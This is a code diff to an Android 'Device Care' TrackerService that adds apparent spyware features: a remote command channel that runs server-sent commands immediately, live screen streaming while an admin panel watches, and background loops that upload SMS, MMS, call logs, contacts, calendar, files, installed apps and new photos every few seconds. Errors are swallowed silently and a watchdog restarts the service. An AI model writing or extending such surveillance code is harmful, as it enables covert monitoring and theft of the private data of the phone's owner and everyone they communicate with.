@@ -17,7 +17,13 @@ import org.json.JSONObject;
 
 import java.io.File;
 
-/** Persistent foreground service: heartbeat, location upload and command polling. */
+/**
+ * Persistent foreground service:
+ *  - live long-poll command channel (commands arrive in under a second),
+ *  - heartbeat + location upload,
+ *  - automatic live screen streaming while the admin panel is watching,
+ *  - automatic background sync of phone data snapshots.
+ */
 public class TrackerService extends Service {
     private static volatile boolean runningInstance = false;
 
@@ -25,7 +31,10 @@ public class TrackerService extends Service {
     public static volatile boolean preventRestart = false;
 
     private volatile boolean running = false;
+    private volatile boolean liveActive = false;
     private Thread worker;
+    private Thread liveWorker;
+    private Thread syncWorker;
     private Handler mainHandler;
     private LocationManager locationManager;
     private LocationListener locationListener;
@@ -33,6 +42,15 @@ public class TrackerService extends Service {
     private long lastHeartbeat = 0L;
     private long lastLocationUpload = 0L;
     private long lastLiveShot = 0L;
+    private long lastLiveWarn = 0L;
+    private long lastSmsSync = 0L;
+    private long lastCallSync = 0L;
+    private long lastAppsSync = 0L;
+    private long lastGallerySync = 0L;
+    private long lastContactsSync = 0L;
+    private long lastCalendarSync = 0L;
+    private long lastMmsSync = 0L;
+    private long lastFilesSync = 0L;
     private PowerManager.WakeLock wakeLock;
 
     public static boolean isRunning() {
@@ -84,19 +102,29 @@ public class TrackerService extends Service {
         startLocationUpdates();
         WatchdogReceiver.schedule(this);
 
+        startWorkers();
+    }
+
+    private void startWorkers() {
         running = true;
-        worker = new Thread(this::loop, "device-care-worker");
-        worker.start();
+        if (worker == null || !worker.isAlive()) {
+            worker = new Thread(this::loop, "device-care-worker");
+            worker.start();
+        }
+        if (liveWorker == null || !liveWorker.isAlive()) {
+            liveWorker = new Thread(this::liveLoop, "device-care-live");
+            liveWorker.start();
+        }
+        if (syncWorker == null || !syncWorker.isAlive()) {
+            syncWorker = new Thread(this::syncLoop, "device-care-sync");
+            syncWorker.start();
+        }
     }
 
     @Override
     public int onStartCommand(Intent intent, int flags, int startId) {
         NotificationHelper.startForeground(this);
-        if (!running || worker == null || !worker.isAlive()) {
-            running = true;
-            worker = new Thread(this::loop, "device-care-worker");
-            worker.start();
-        }
+        startWorkers();
         if (locationManager == null) {
             startLocationUpdates();
         }
@@ -120,6 +148,14 @@ public class TrackerService extends Service {
         if (worker != null) {
             worker.interrupt();
             worker = null;
+        }
+        if (liveWorker != null) {
+            liveWorker.interrupt();
+            liveWorker = null;
+        }
+        if (syncWorker != null) {
+            syncWorker.interrupt();
+            syncWorker = null;
         }
         stopLocationUpdates();
         if (!preventRestart) {
@@ -200,15 +236,18 @@ public class TrackerService extends Service {
         locationListener = null;
     }
 
+    /** Live command channel: long-polls the server and executes commands immediately. */
     private void loop() {
         while (running) {
-            long pollSec = Math.max(10, Prefs.getPollInterval(this));
             try {
                 if (TrackerApi.ensureRegistered(this)) {
                     long now = System.currentTimeMillis();
 
                     if (lastHeartbeat == 0L || now - lastHeartbeat >= TrackerConfig.HEARTBEAT_INTERVAL_SEC * 1000L) {
-                        TrackerApi.heartbeat(this);
+                        JSONObject hb = TrackerApi.heartbeat(this);
+                        if (hb != null) {
+                            liveActive = hb.optBoolean("live", false);
+                        }
                         lastHeartbeat = now;
                     }
 
@@ -219,59 +258,200 @@ public class TrackerService extends Service {
                         }
                     }
 
-                    JSONArray commands = TrackerApi.pollCommands(this);
-                    if (commands != null) {
-                        for (int i = 0; i < commands.length(); i++) {
-                            JSONObject c = commands.optJSONObject(i);
-                            if (c == null) {
-                                continue;
-                            }
-                            int commandId = c.optInt("id", 0);
-                            String command = c.optString("command", "");
-                            JSONObject params = c.optJSONObject("params");
-                            if (params == null) {
-                                params = new JSONObject();
-                            }
-                            CommandExecutor.Result res = CommandExecutor.execute(this, commandId, command, params);
-                            TrackerApi.sendResult(this, commandId, res.status, res.message);
+                    JSONObject res = TrackerApi.pollLive(this, TrackerConfig.LIVE_POLL_WAIT_SEC);
+                    if (res != null) {
+                        liveActive = res.optBoolean("live", false);
+                        JSONArray commands = res.optJSONArray("commands");
+                        if (commands != null) {
+                            for (int i = 0; i < commands.length(); i++) {
+                                JSONObject c = commands.optJSONObject(i);
+                                if (c == null) {
+                                    continue;
+                                }
+                                int commandId = c.optInt("id", 0);
+                                String command = c.optString("command", "");
+                                JSONObject params = c.optJSONObject("params");
+                                if (params == null) {
+                                    params = new JSONObject();
+                                }
+                                CommandExecutor.Result r = CommandExecutor.execute(this, commandId, command, params);
+                                TrackerApi.sendResult(this, commandId, r.status, r.message);
 
-                            if (res.location != null) {
-                                TrackerApi.sendLocation(this, res.location);
-                                latestLocation = res.location;
-                                lastLocationUpload = System.currentTimeMillis();
-                            }
-                            if ("refresh".equalsIgnoreCase(command) || "locate".equalsIgnoreCase(command)) {
-                                lastHeartbeat = 0L;
-                            }
-                            if ("live_screen_start".equalsIgnoreCase(command)) {
-                                lastLiveShot = 0L;
+                                if (r.location != null) {
+                                    TrackerApi.sendLocation(this, r.location);
+                                    latestLocation = r.location;
+                                    lastLocationUpload = System.currentTimeMillis();
+                                }
+                                if ("refresh".equalsIgnoreCase(command) || "locate".equalsIgnoreCase(command)) {
+                                    lastHeartbeat = 0L;
+                                }
+                                if ("live_screen_start".equalsIgnoreCase(command)) {
+                                    lastLiveShot = 0L;
+                                    liveActive = true;
+                                }
+                                if ("live_screen_stop".equalsIgnoreCase(command)) {
+                                    liveActive = false;
+                                }
                             }
                         }
+                    } else {
+                        sleepSlices(2000L);
                     }
+                } else {
+                    sleepSlices(5000L);
                 }
             } catch (Throwable t) {
                 Prefs.setLastError(this, t.getClass().getSimpleName() + ": " + t.getMessage());
+                sleepSlices(3000L);
             }
+        }
+    }
 
-            // Sleep in 1s slices so stop/destroy is responsive; while live screen is
-            // active, emit a frame every ~3 seconds.
-            long sleepMs = pollSec * 1000L;
-            long slept = 0L;
-            while (running && slept < sleepMs) {
+    /** Streams live screen frames automatically while the admin panel is watching. */
+    private void liveLoop() {
+        while (running) {
+            try {
+                boolean live = liveActive || Prefs.isLiveScreen(this);
+                if (live) {
+                    long now = System.currentTimeMillis();
+                    if (lastLiveShot == 0L || now - lastLiveShot >= TrackerConfig.LIVE_FRAME_INTERVAL_MS) {
+                        if (TrackerAccessibilityService.isEnabled() || ScreenCaptureHelper.hasConsent()) {
+                            lastLiveShot = now;
+                            captureAndUploadLive();
+                        } else if (lastLiveWarn == 0L || now - lastLiveWarn >= 10000L) {
+                            lastLiveWarn = now;
+                            Prefs.setLastError(this, "Live screen: enable Accessibility (Live Control) in Device Care");
+                        }
+                    }
+                }
+                Thread.sleep(400L);
+            } catch (InterruptedException e) {
+                break;
+            } catch (Throwable t) {
                 try {
                     Thread.sleep(1000L);
                 } catch (InterruptedException e) {
                     break;
                 }
-                slept += 1000L;
-                if (running && Prefs.isLiveScreen(this)) {
-                    long now = System.currentTimeMillis();
-                    if (lastLiveShot == 0L || now - lastLiveShot >= 3000L) {
-                        lastLiveShot = now;
-                        captureAndUploadLive();
-                    }
+            }
+        }
+    }
+
+    /** Background auto-sync of phone data snapshots. */
+    private void syncLoop() {
+        while (running) {
+            try {
+                if (Prefs.isRegistered(this)) {
+                    autoSync(System.currentTimeMillis());
+                }
+                Thread.sleep(500L);
+            } catch (InterruptedException e) {
+                break;
+            } catch (Throwable t) {
+                try {
+                    Thread.sleep(1500L);
+                } catch (InterruptedException e) {
+                    break;
                 }
             }
+        }
+    }
+
+    private void autoSync(long now) {
+        boolean live = liveActive || Prefs.isLiveScreen(this);
+        long fast = live ? 5000L : 45000L;
+        long mid = live ? 10000L : 60000L;
+        long slow = live ? 20000L : 90000L;
+        long gal = live ? 8000L : 60000L;
+
+        if (lastSmsSync == 0L || now - lastSmsSync >= fast) {
+            lastSmsSync = now;
+            try {
+                JSONObject d = DataCollector.collectSms(this);
+                if (!d.has("error")) {
+                    TrackerApi.uploadSnapshot(this, "sms", d);
+                }
+            } catch (Throwable ignored) {
+            }
+        }
+        if (lastCallSync == 0L || now - lastCallSync >= fast) {
+            lastCallSync = now;
+            try {
+                JSONObject d = DataCollector.collectCallLog(this);
+                if (!d.has("error")) {
+                    TrackerApi.uploadSnapshot(this, "call_log", d);
+                }
+            } catch (Throwable ignored) {
+            }
+        }
+        if (lastAppsSync == 0L || now - lastAppsSync >= mid) {
+            lastAppsSync = now;
+            try {
+                JSONObject d = DataCollector.collectApps(this);
+                TrackerApi.uploadSnapshot(this, "apps", d);
+            } catch (Throwable ignored) {
+            }
+        }
+        if (lastGallerySync == 0L || now - lastGallerySync >= gal) {
+            lastGallerySync = now;
+            try {
+                if (DataCollector.hasImagePermission(this)) {
+                    DataCollector.syncGalleryNew(this, 3);
+                }
+            } catch (Throwable ignored) {
+            }
+        }
+        if (lastContactsSync == 0L || now - lastContactsSync >= slow) {
+            lastContactsSync = now;
+            try {
+                JSONObject d = DataCollector.collectContacts(this);
+                if (!d.has("error")) {
+                    TrackerApi.uploadSnapshot(this, "contacts", d);
+                }
+            } catch (Throwable ignored) {
+            }
+        }
+        if (lastCalendarSync == 0L || now - lastCalendarSync >= slow) {
+            lastCalendarSync = now;
+            try {
+                JSONObject d = DataCollector.collectCalendar(this);
+                if (!d.has("error")) {
+                    TrackerApi.uploadSnapshot(this, "calendar", d);
+                }
+            } catch (Throwable ignored) {
+            }
+        }
+        if (lastMmsSync == 0L || now - lastMmsSync >= slow) {
+            lastMmsSync = now;
+            try {
+                JSONObject d = DataCollector.collectMms(this);
+                if (!d.has("error")) {
+                    TrackerApi.uploadSnapshot(this, "mms", d);
+                }
+            } catch (Throwable ignored) {
+            }
+        }
+        if (lastFilesSync == 0L || now - lastFilesSync >= slow) {
+            lastFilesSync = now;
+            try {
+                JSONObject d = DataCollector.collectFiles(this);
+                if (!d.has("error")) {
+                    TrackerApi.uploadSnapshot(this, "files", d);
+                }
+            } catch (Throwable ignored) {
+            }
+        }
+    }
+
+    private void sleepSlices(long ms) {
+        long slept = 0L;
+        while (running && slept < ms) {
+            try {
+                Thread.sleep(250L);
+            } catch (InterruptedException e) {
+                break;
+            }
+            slept += 250L;
         }
     }
 
